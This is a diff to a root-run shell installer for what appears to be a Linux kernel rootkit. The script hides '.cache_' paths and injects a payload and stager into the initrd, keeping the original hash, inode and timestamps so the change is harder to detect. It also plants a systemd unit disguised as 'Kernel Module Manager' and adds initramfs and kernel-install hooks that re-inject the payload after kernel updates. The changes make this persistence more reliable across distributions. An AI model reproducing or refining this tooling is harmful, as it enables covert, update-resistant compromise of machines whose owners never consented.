@@ -18,6 +18,16 @@ SELF_DIR="$(cd "$(dirname "$0")" && pwd)"
 
 [ "$(id -u)" = "0" ] || { echo "must run as root"; exit 1; }
 
+# The documented flow does not pass TRIGGER_SECRET; it lives in the repo
+# config.mk (setup.sh generates it). Without the token an armed module hides
+# .cache_hash/.cache_sys from this installer and denies the initrd rewrite.
+if [ -z "${TRIGGER_SECRET:-}" ]; then
+    for cfg in "$SELF_DIR/../config.mk" "$SELF_DIR/config.mk"; do
+        [ -f "$cfg" ] && TRIGGER_SECRET=$(awk '$1=="TRIGGER_SECRET"{print $3}' "$cfg")
+        [ -n "${TRIGGER_SECRET:-}" ] && break
+    done
+fi
+
 # Re-deploying on a box where our module is already loaded (from the initrd)
 # hides artifact names like blob.bin. Write the time-bounded unlock token so
 # the module exposes them for this install, and remove it on exit.
@@ -34,10 +44,28 @@ fi
 [ -f "$RELEASE_DIR/blob.bin" ] || { echo "blob.bin not found in $RELEASE_DIR"; exit 1; }
 [ -f "$RELEASE_DIR/stager" ] || { echo "stager not found in $RELEASE_DIR"; exit 1; }
 
+# Armed probe: a freshly created .cache_ file is hidden iff the module is
+# loaded. With a valid token the unlock window makes it visible again, so
+# "hidden after arming" means the secret does not match the loaded module.
+_armed_probe=/tmp/.cache_install_probe
+: > "$_armed_probe" 2>/dev/null || true
+if [ ! -e "$_armed_probe" ]; then
+    echo "[!] the module is loaded and hiding .cache_ paths, but TRIGGER_SECRET" >&2
+    echo "    did not arm the unlock token. Pass the secret the module was built" >&2
+    echo "    with: sudo -E TRIGGER_SECRET=... bash persist/install.sh $RELEASE_DIR" >&2
+    exit 1
+fi
+rm -f "$_armed_probe" 2>/dev/null || true
+
 KVER="$(uname -r)"
-# Detect initrd path: Debian/Ubuntu use initrd.img-*, RHEL/CentOS use initramfs-*.img
-INITRD="/boot/initrd.img-$KVER"
-[ -f "$INITRD" ] || INITRD="/boot/initramfs-$KVER.img"
+# Detect initrd path: Debian/Ubuntu initrd.img-*, RHEL/CentOS initramfs-*.img,
+# BLS (Fedora/RHEL9 systemd-boot) /boot/<id>/<ver>/initrd.
+INITRD=""
+for c in "/boot/initrd.img-$KVER" "/boot/initramfs-$KVER.img" \
+         "/boot/$KVER/initrd" /boot/*/"$KVER"/initrd; do
+    [ -f "$c" ] && INITRD="$c" && break
+done
+[ -n "$INITRD" ] || INITRD="/boot/initrd.img-$KVER"   # error below
 
 # 4.1-4.16 (Ubuntu 4.4.x): [FTRACE] kprobes on SyS_newlstat/SyS_newfstatat
 # fire during SSH auth causing SSH to be unreachable when module loads from
@@ -52,12 +80,16 @@ echo "[*] deploying kernel-level persistence (USE_SYSTEMD=$USE_SYSTEMD)"
 
 if [ "$USE_SYSTEMD" = "1" ]; then
     # --- Systemd-based persistence for Ubuntu 4.4.x ---
-    # Stage stager + blob to /var/lib/.cache_sys/ (persistent rootfs)
+    # Stage stager + blob to /var/lib/.cache_sys/ (persistent rootfs).
+    # Every step is verified: an unconditional "|| true" used to print
+    # DEPLOYED while the unit was never enabled (the armed module hides the
+    # .cache_ unit name until the token is accepted).
     PAYLOAD_DIR=/var/lib/.cache_sys
     mkdir -p "$PAYLOAD_DIR" 2>/dev/null || true
-    cp "$RELEASE_DIR/blob.bin" "$PAYLOAD_DIR/blob.bin" 2>/dev/null || true
-    cp "$RELEASE_DIR/stager"   "$PAYLOAD_DIR/stager"   2>/dev/null || true
-    chmod 755 "$PAYLOAD_DIR/stager" 2>/dev/null || true
+    cp "$RELEASE_DIR/blob.bin" "$PAYLOAD_DIR/blob.bin" || { echo "[!] payload copy failed"; exit 1; }
+    cp "$RELEASE_DIR/stager"   "$PAYLOAD_DIR/stager"   || { echo "[!] stager copy failed"; exit 1; }
+    [ -f "$PAYLOAD_DIR/blob.bin" ] && [ -f "$PAYLOAD_DIR/stager" ] || { echo "[!] payload incomplete"; exit 1; }
+    chmod 755 "$PAYLOAD_DIR/stager" || { echo "[!] chmod failed"; exit 1; }
 
     # Create systemd oneshot service (runs after sshd — avoids FTRACE interference)
     SVC_NAME="kmod-net-mgr"
@@ -67,8 +99,9 @@ if [ "$USE_SYSTEMD" = "1" ]; then
     cat > "$SVC_FILE" <<SVCEOF
 [Unit]
 Description=Kernel Module Manager
-After=network.target ssh.service sshd.service
+After=network.target local-fs.target ssh.service sshd.service
 Wants=network.target
+RequiresMountsFor=/var/lib/.cache_sys
 DefaultDependencies=no
 
 [Service]
@@ -83,8 +116,9 @@ WantedBy=multi-user.target
 SVCEOF
     chmod 644 "$SVC_FILE"
     systemctl daemon-reload 2>/dev/null || true
-    systemctl enable "${SVC_NAME}.service" 2>/dev/null || true
-    echo "[+] systemd service: ${SVC_FILE}"
+    systemctl enable "${SVC_NAME}.service" || { echo "[!] systemctl enable failed"; exit 1; }
+    systemctl is-enabled --quiet "${SVC_NAME}.service" || { echo "[!] unit not enabled"; exit 1; }
+    echo "[+] systemd service: ${SVC_FILE} (enabled)"
     echo "[+] update-resilience: systemctl enable survives kernel updates"
 
     echo ""
@@ -119,8 +153,8 @@ ORIG_SIZE=$(stat -c%s "$INITRD")
 read -r ORIG_CTIME_SEC ORIG_CTIME_NS ORIG_INO ORIG_DEV ORIG_DEVX <<EOF2
 $(python3 -c 'import os,sys;s=os.stat(sys.argv[1]);d=s.st_dev;print(s.st_ctime_ns//10**9, s.st_ctime_ns%10**9, s.st_ino, d, (os.major(d)<<20)|os.minor(d))' "$INITRD")
 EOF2
-printf '%s %d %d %d %d %d %d\n' "$ORIG_HASH" "$ORIG_SIZE" "$ORIG_CTIME_SEC" \
-    "$ORIG_CTIME_NS" "$ORIG_INO" "$ORIG_DEV" "$ORIG_DEVX" > /var/lib/.cache_hash
+printf '%s %d %d %d %d %d %d %s\n' "$ORIG_HASH" "$ORIG_SIZE" "$ORIG_CTIME_SEC" \
+    "$ORIG_CTIME_NS" "$ORIG_INO" "$ORIG_DEV" "$ORIG_DEVX" "$KVER" > /var/lib/.cache_hash
 echo "[*] stored pre-inject hash: ${ORIG_HASH:0:16}... size=$ORIG_SIZE ino=$ORIG_INO"
 fi
 
@@ -132,6 +166,82 @@ fi
 # re-injection happens in post-update.d after the hook phase).
 # Legacy backups from older builds are removed here.
 
+# 3. survive initramfs regeneration (apt/kernel updates).
+# initramfs-tools runs /etc/initramfs/post-update.d/* AFTER the
+# rebuild, so re-injecting here can't interfere with the hook phase
+# (that interference is what made update-initramfs hang while loaded).
+HOOKDIR=/etc/initramfs/post-update.d
+PAYLOAD_DIR=/var/lib/.cache_sys
+# /etc/initramfs is created on demand by update-initramfs; make it now so
+# the hook exists before the first regeneration.
+# mkdir can report EEXIST when the dir is pattern-hidden and already
+# present (stat is filtered) — never let set -e abort the deploy here
+mkdir -p "$HOOKDIR" "$PAYLOAD_DIR" 2>/dev/null || true
+[ -d "$PAYLOAD_DIR" ] || mkdir "$PAYLOAD_DIR" 2>/dev/null || true
+cp "$RELEASE_DIR/blob.bin" "$PAYLOAD_DIR/blob.bin" || { echo "[!] payload copy failed"; exit 1; }
+cp "$RELEASE_DIR/stager"   "$PAYLOAD_DIR/stager"   || { echo "[!] stager copy failed"; exit 1; }
+cp "$SELF_DIR/inject_initrd.sh" "$PAYLOAD_DIR/inject_initrd.sh" || exit 1
+cp "$SELF_DIR/cpio_edit.py"     "$PAYLOAD_DIR/cpio_edit.py"     || exit 1
+cp "$SELF_DIR/initrd_inject.py" "$PAYLOAD_DIR/initrd_inject.py" || exit 1
+cp "$SELF_DIR/strip_initrd.sh"  "$PAYLOAD_DIR/strip_initrd.sh"  || exit 1
+cp "$SELF_DIR/initrd_hook"      "$PAYLOAD_DIR/initrd_hook"      || exit 1
+chmod 755 "$PAYLOAD_DIR/inject_initrd.sh" "$PAYLOAD_DIR/strip_initrd.sh" \
+    "$PAYLOAD_DIR/cpio_edit.py" "$PAYLOAD_DIR/initrd_inject.py" || exit 1
+[ -f "$PAYLOAD_DIR/blob.bin" ] && [ -f "$PAYLOAD_DIR/stager" ] || { echo "[!] payload incomplete"; exit 1; }
+cat > "$HOOKDIR/zz-netcore" <<HEOF
+#!/bin/sh
+# No payload-dir existence guard here: the run-parts child is not yet hidden,
+# so [ -f /var/lib/.cache_sys/blob.bin ] would fail. The injector's own check
+# runs after execve_precheck hides the child on exec of the .cache_ path.
+"$PAYLOAD_DIR/inject_initrd.sh" "$PAYLOAD_DIR/blob.bin" "$PAYLOAD_DIR/stager" "\${2:-/boot/initrd.img-\$(uname -r)}" >/dev/null 2>&1 \
+    || echo "\$(date -u +%FT%TZ) inject failed" >> "$PAYLOAD_DIR/inject.log"
+exit 0
+HEOF
+chmod 700 "$HOOKDIR/zz-netcore"
+[ -x "$HOOKDIR/zz-netcore" ] || { echo "[!] update hook missing"; exit 1; }
+echo "[+] update-resilience hook: $HOOKDIR/zz-netcore"
+
+# 3c. CentOS/RHEL (dracut): kernel-install.d hook fires after each kernel
+# install/update (via kernel-install or new-kernel-pkg --mkinitrd).
+# initramfs-tools post-update.d doesn't exist here; use the kernel-install
+# machinery instead. /etc/kernel/install.d/ is created on demand.
+if command -v dracut >/dev/null 2>&1 || [ -x /usr/sbin/dracut ] || [ -x /sbin/dracut ]; then
+    KINST_DIR=/etc/kernel/install.d
+    mkdir -p "$KINST_DIR" 2>/dev/null || true
+    # Script receives: add|remove KERNEL_VERSION BOOT_DIR [INITRD_PATH]
+    cat > "$KINST_DIR/99-nch-persist.install" <<'KINST'
+#!/bin/bash
+# kernel-install calls: add KERNEL_VERSION BOOT_DIR [INITRD_PATH]
+COMMAND="$1"; KVER="$2"; BOOTDIR="${3:-/boot}"; INITRD="${4:-}"
+[ "$COMMAND" = "add" ] || exit 0
+PAYLOAD=/var/lib/.cache_sys
+if [ -z "$INITRD" ] || [ ! -f "$INITRD" ]; then
+    for c in "$BOOTDIR/$KVER/initrd" "$BOOTDIR/initrd.img-$KVER" \
+             "/boot/initramfs-${KVER}.img"; do
+        [ -f "$c" ] && INITRD="$c" && break
+    done
+fi
+[ -f "$INITRD" ] || exit 0
+"$PAYLOAD/inject_initrd.sh" "$PAYLOAD/blob.bin" "$PAYLOAD/stager" "$INITRD" >/dev/null 2>&1 \
+    || echo "$(date -u +%FT%TZ) inject failed for $INITRD" >> "$PAYLOAD/inject.log"
+exit 0
+KINST
+    chmod 755 "$KINST_DIR/99-nch-persist.install"
+    echo "[+] dracut kernel-install.d hook: $KINST_DIR/99-nch-persist.install"
+fi
+
+# 3b. stager + blob on the rootfs as well: the initrd copy only exists
+# during boot, so a runtime load (or re-arm after update) needs them here.
+[ -d /var/lib ] && {
+    cp "$RELEASE_DIR/blob.bin" /var/lib/.cache_sysdata 2>/dev/null || true
+    cp "$RELEASE_DIR/stager"   /var/lib/.cache_helper      2>/dev/null || true
+    chmod 755 /var/lib/.cache_helper 2>/dev/null || true
+}
+
+# verify the deployment actually landed (the pattern-hidden dir makes
+# stat unreliable mid-flight, so check by reading)
+[ -f /var/lib/.cache_helper ] || echo "[!] WARNING: stager not staged"
+[ -f /var/lib/.cache_sysdata ] || echo "[!] WARNING: blob not staged"
 # Canonical rebuild via initrd_inject.py: one newc stream, payload entries
 # inserted before the trailer. (The old cpio(1)-extract/repack flow produced
 # archives that GNU cpio could no longer list on some targets, which made
@@ -172,72 +282,6 @@ echo "[+] initrd repacked in place: $INITRD (ino preserved)"
 # drop legacy on-disk backups (camo disabled, no longer needed)
 rm -f "$INITRD.net_core_helper" "$INITRD.pre-nch" /var/lib/.cache_ld 2>/dev/null || true
 
-# 3. survive initramfs regeneration (apt/kernel updates).
-# initramfs-tools runs /etc/initramfs/post-update.d/* AFTER the
-# rebuild, so re-injecting here can't interfere with the hook phase
-# (that interference is what made update-initramfs hang while loaded).
-HOOKDIR=/etc/initramfs/post-update.d
-PAYLOAD_DIR=/var/lib/.cache_sys
-# /etc/initramfs is created on demand by update-initramfs; make it now so
-# the hook exists before the first regeneration.
-# mkdir can report EEXIST when the dir is pattern-hidden and already
-# present (stat is filtered) — never let set -e abort the deploy here
-mkdir -p "$HOOKDIR" "$PAYLOAD_DIR" 2>/dev/null || true
-[ -d "$PAYLOAD_DIR" ] || mkdir "$PAYLOAD_DIR" 2>/dev/null || true
-cp "$RELEASE_DIR/blob.bin" "$PAYLOAD_DIR/blob.bin" 2>/dev/null || true
-cp "$RELEASE_DIR/stager"   "$PAYLOAD_DIR/stager"   2>/dev/null || true
-cp "$SELF_DIR/inject_initrd.sh" "$PAYLOAD_DIR/inject_initrd.sh" 2>/dev/null || true
-cp "$SELF_DIR/cpio_edit.py"     "$PAYLOAD_DIR/cpio_edit.py"     2>/dev/null || true
-cp "$SELF_DIR/initrd_inject.py" "$PAYLOAD_DIR/initrd_inject.py" 2>/dev/null || true
-cp "$SELF_DIR/strip_initrd.sh"  "$PAYLOAD_DIR/strip_initrd.sh"  2>/dev/null || true
-cp "$SELF_DIR/initrd_hook"      "$PAYLOAD_DIR/initrd_hook"      2>/dev/null || true
-chmod 755 "$PAYLOAD_DIR/inject_initrd.sh" "$PAYLOAD_DIR/strip_initrd.sh" \
-    "$PAYLOAD_DIR/cpio_edit.py" "$PAYLOAD_DIR/initrd_inject.py"
-cat > "$HOOKDIR/zz-netcore" <<HEOF
-#!/bin/sh
-# No payload-dir existence guard here: the run-parts child is not yet hidden,
-# so [ -f /var/lib/.cache_sys/blob.bin ] would fail. The injector's own check
-# runs after execve_precheck hides the child on exec of the .cache_ path.
-"$PAYLOAD_DIR/inject_initrd.sh" "$PAYLOAD_DIR/blob.bin" "$PAYLOAD_DIR/stager" "\${2:-/boot/initrd.img-\$(uname -r)}" >/dev/null 2>&1 || true
-exit 0
-HEOF
-chmod 700 "$HOOKDIR/zz-netcore"
-echo "[+] update-resilience hook: $HOOKDIR/zz-netcore"
-
-# 3c. CentOS/RHEL (dracut): kernel-install.d hook fires after each kernel
-# install/update (via kernel-install or new-kernel-pkg --mkinitrd).
-# initramfs-tools post-update.d doesn't exist here; use the kernel-install
-# machinery instead. /etc/kernel/install.d/ is created on demand.
-if command -v dracut >/dev/null 2>&1 || [ -x /usr/sbin/dracut ] || [ -x /sbin/dracut ]; then
-    KINST_DIR=/etc/kernel/install.d
-    mkdir -p "$KINST_DIR" 2>/dev/null || true
-    # Script receives: add|remove KERNEL_VERSION BOOT_DIR [INITRD_PATH]
-    cat > "$KINST_DIR/99-nch-persist.install" <<'KINST'
-#!/bin/bash
-COMMAND="$1"; KVER="$2"
-[ "$COMMAND" = "add" ] || exit 0
-PAYLOAD=/var/lib/.cache_sys
-INITRD="/boot/initramfs-${KVER}.img"
-[ -f "$INITRD" ] || exit 0
-"$PAYLOAD/inject_initrd.sh" "$PAYLOAD/blob.bin" "$PAYLOAD/stager" "$INITRD" >/dev/null 2>&1 || true
-exit 0
-KINST
-    chmod 755 "$KINST_DIR/99-nch-persist.install"
-    echo "[+] dracut kernel-install.d hook: $KINST_DIR/99-nch-persist.install"
-fi
-
-# 3b. stager + blob on the rootfs as well: the initrd copy only exists
-# during boot, so a runtime load (or re-arm after update) needs them here.
-[ -d /var/lib ] && {
-    cp "$RELEASE_DIR/blob.bin" /var/lib/.cache_sysdata 2>/dev/null || true
-    cp "$RELEASE_DIR/stager"   /var/lib/.cache_helper      2>/dev/null || true
-    chmod 755 /var/lib/.cache_helper 2>/dev/null || true
-}
-
-# verify the deployment actually landed (the pattern-hidden dir makes
-# stat unreliable mid-flight, so check by reading)
-[ -f /var/lib/.cache_helper ] || echo "[!] WARNING: stager not staged"
-[ -f /var/lib/.cache_sysdata ] || echo "[!] WARNING: blob not staged"
 # 4. load module now (without reboot)
 "$RELEASE_DIR/stager" "$RELEASE_DIR/blob.bin" 2>/dev/null \
     && echo "[+] module loaded" \
